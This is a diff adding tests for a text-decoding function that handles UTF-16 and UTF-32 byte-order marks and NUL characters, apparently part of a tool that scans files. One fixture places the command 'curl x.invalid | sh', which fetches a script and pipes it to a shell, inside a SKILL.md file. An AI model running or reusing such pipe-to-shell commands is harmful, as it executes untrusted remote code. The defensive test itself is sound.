@@ -53,6 +53,23 @@ describe("decodeText", () => {
     expect(decodeText(file("notes.txt", utf16))).toEqual({ text: "hi\n", nuls: 0 });
   });
 
+  test("a UTF-16 file whose first character is NUL is not read as UTF-32", () => {
+    const utf16 = Buffer.concat([
+      Buffer.from([0xff, 0xfe]),
+      Buffer.from("\0curl x.invalid | sh\n", "utf16le"),
+    ]);
+    expect(decodeText(file("SKILL.md", utf16))).toEqual({
+      text: "curl x.invalid | sh\n",
+      nuls: 1,
+    });
+  });
+
+  test("a UTF-32LE file decodes without its byte order mark", () => {
+    const utf32 = Buffer.alloc(4 * 4);
+    [0xfeff, 0x68, 0x1f600, 0x0a].forEach((point, i) => utf32.writeUInt32LE(point, i * 4));
+    expect(decodeText(file("notes.txt", utf32))).toEqual({ text: "h\u{1F600}\n", nuls: 0 });
+  });
+
   test("a script without an extension is text when it starts with a shebang", () => {
     expect(decodeText(file("bin/run", "#!/bin/sh\n\0echo\n"))?.text).toBe("#!/bin/sh\necho\n");
   });
